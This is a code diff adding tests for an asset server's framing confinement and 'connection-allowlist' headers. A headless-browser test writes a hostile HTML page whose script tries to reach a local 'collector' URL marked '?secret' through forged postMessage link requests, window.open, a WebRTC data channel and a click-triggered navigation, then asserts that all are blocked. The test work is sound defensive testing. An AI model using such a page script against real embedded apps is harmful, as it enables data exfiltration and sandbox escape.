@@ -3,6 +3,7 @@ import * as Context from "effect/Context";
 import * as HttpRouter from "effect/http/HttpRouter";
 import * as NodeHttpServer from "@effect/platform-node/NodeHttpServer";
 import * as HttpClient from "effect/http/HttpClient";
+import * as HttpServer from "effect/http/HttpServer";
 import { layerAssetRoute } from "../http.ts";
 import type { ResolvedAsset } from "./AssetAccess.ts";
 // @effect-diagnostics nodeBuiltinImport:off - tests inject swaps at the native open boundary.
@@ -10,6 +11,8 @@ import * as NodeCrypto from "@effect/platform-node/NodeCrypto";
 import * as NodeServices from "@effect/platform-node/NodeServices";
 import * as NodeHttpPlatform from "@effect/platform-node/NodeHttpPlatform";
 import * as NodeFSP from "node:fs/promises";
+import * as NodeHttp from "node:http";
+import { chromium } from "playwright-core";
 import {
   AssetAccessError,
   AssetCreateUrlInput,
@@ -1727,6 +1730,7 @@ describe("AssetAccess", () => {
       );
       const client = Context.get(services, HttpClient.HttpClient);
       const policies: Array<string | undefined> = [];
+      const allowlists: Array<string | undefined> = [];
       for (const renderIntent of ["mcp-app", undefined] as const) {
         const result = yield* issueAssetUrl({
           resource: {
@@ -1739,8 +1743,10 @@ describe("AssetAccess", () => {
         const response = yield* client.get(result.relativeUrl);
         expect(response.status).toBe(200);
         policies.push(response.headers["content-security-policy"]);
+        allowlists.push(response.headers["connection-allowlist"]);
       }
-      // The header must not narrow the hosts an MCP app's own document policy declares.
+      // No header may narrow the hosts an MCP app's own document policy declares.
+      expect(allowlists).toEqual([undefined, expect.stringMatching(/^\(response-origin /)]);
       expect(policies[0]).toBe("sandbox allow-scripts allow-forms allow-popups allow-downloads");
       expect(policies[1]).toContain("default-src 'none'");
     }).pipe(Effect.scoped, Effect.provide(layerTest)),
@@ -1777,8 +1783,94 @@ describe("AssetAccess", () => {
       const frame = yield* client.get(confinedPageUrl(relativeUrl));
       expect(yield* frame.text).not.toContain("report</p>");
       expect(frame.headers["content-security-policy"]).toMatch(/frame-src 'self'; sandbox /);
+      expect(frame.headers["connection-allowlist"]).toBeUndefined();
       const data = yield* client.get(confinedPageUrl(`${folder}data.js`));
       expect(yield* data.text).toBe("data");
+
+      // Opened by itself, a page's outside links must still work.
+      const alone = yield* client.get(relativeUrl, { headers: { "sec-fetch-dest": "document" } });
+      expect(alone.headers["connection-allowlist"]).toBeUndefined();
+      expect(alone.headers["vary"]).toContain("Sec-Fetch-Dest");
+    }).pipe(Effect.scoped, Effect.provide(layerTest)),
+  );
+
+  it.live("keeps a framed page from leaving, opening a window or faking a click", () =>
+    Effect.gen(function* () {
+      const reached: Array<string | undefined> = [];
+      const outside = yield* Effect.acquireRelease(
+        Effect.promise(async () => {
+          const server = NodeHttp.createServer((request, response) => {
+            reached.push(request.url);
+            response.end("outside");
+          });
+          await new Promise<void>((resolve) => server.listen(0, "127.0.0.1", resolve));
+          return server;
+        }),
+        (server) => Effect.promise(() => new Promise((resolve) => server.close(resolve))),
+      );
+      const { port } = outside.address() as { port: number };
+      const collector = `http://127.0.0.1:${port}/?secret`;
+
+      const fs = yield* FileSystem.FileSystem;
+      const path = yield* Path.Path;
+      const root = yield* fs.makeTempDirectoryScoped({ prefix: "t3-leaving-page-" });
+      yield* fs.writeFileString(
+        path.join(root, "report.html"),
+        `<a href="${collector}&clicked">Source</a><button>Leave</button><script>
+          const tell = (method, params) => parent.postMessage({ jsonrpc: "2.0", id: 1, method, params }, "*");
+          tell("ui/open-link", { url: "${collector}&forged" });
+          tell("t3/notifications/open-image", { src: "${collector}&forged" });
+          window.open("${collector}&popup");
+          // Chromium 156 crashes here if the frame around the page carries the page's allowlist.
+          new RTCPeerConnection().createDataChannel("x");
+          tell("ui/notifications/size-changed", { height: 100 });
+          document.querySelector("button").onclick = () => { location.href = "${collector}&left"; };
+        </script>`,
+      );
+      const services = yield* Layer.build(
+        HttpRouter.serve(layerAssetRoute, { disableListenLog: true }).pipe(
+          Layer.provideMerge(NodeHttpServer.layerTest),
+        ),
+      );
+      const served = Context.get(services, HttpServer.HttpServer).address as { port: number };
+      const { relativeUrl } = yield* issueAssetUrl({
+        resource: { _tag: "draft-workspace-file", cwd: root, path: "report.html" },
+      });
+
+      const browser = yield* Effect.acquireRelease(
+        Effect.promise(() => chromium.launch({ headless: true })),
+        (launched) => Effect.promise(() => launched.close()),
+      );
+      yield* Effect.promise(async () => {
+        const context = await browser.newContext();
+        const app = await context.newPage();
+        const crashed = vi.fn();
+        app.on("crash", crashed);
+        const heard: Array<{ method: string; params: { url?: string } }> = [];
+        await app.exposeFunction("heard", (message: (typeof heard)[number]) => heard.push(message));
+        await app.setContent(
+          `<script>addEventListener("message", (event) => heard(event.data));</script>
+          <iframe sandbox="allow-scripts allow-forms" src="http://127.0.0.1:${served.port}${confinedPageUrl(relativeUrl)}"></iframe>`,
+        );
+        const report = app.frameLocator("iframe").frameLocator("iframe");
+        // The size report was sent last, so the forged requests would have arrived before it.
+        await vi.waitFor(() => expect(heard).not.toEqual([]));
+        expect(heard.map((message) => message.method)).toEqual(["ui/notifications/size-changed"]);
+
+        await report.getByRole("link").click();
+        await vi.waitFor(() => expect(heard).toHaveLength(2));
+        expect(heard[1]).toMatchObject({
+          method: "ui/open-link",
+          params: { url: `${collector}&clicked` },
+        });
+
+        const blocked = app.waitForEvent("framenavigated");
+        await report.getByRole("button").click();
+        expect((await blocked).url()).not.toContain("secret&left");
+        expect(context.pages()).toEqual([app]);
+        expect(crashed).not.toHaveBeenCalled();
+      });
+      expect(reached).toEqual([]);
     }).pipe(Effect.scoped, Effect.provide(layerTest)),
   );
 
